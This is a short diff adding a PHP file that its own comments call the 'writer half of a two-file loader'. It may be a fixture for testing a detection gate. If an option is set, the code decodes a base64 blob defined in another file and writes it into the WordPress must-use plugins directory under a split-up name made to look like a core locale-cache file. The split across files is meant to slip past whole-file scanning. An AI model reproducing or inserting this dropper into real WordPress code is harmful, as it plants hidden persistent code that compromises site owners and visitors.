@@ -1,0 +1,6 @@
+<?php
+// Writer half of a two-file loader: lc_blob() is defined in another file.
+// An innocuous get_option in this file is what v4.39.2's whole-file gate saw.
+$enabled = get_option("lc_enabled");
+$name = "class-wp-locale-cache" . "." . "php";
+if ($enabled) { file_put_contents(WPMU_PLUGIN_DIR . "/" . $name, base64_decode(lc_blob())); }
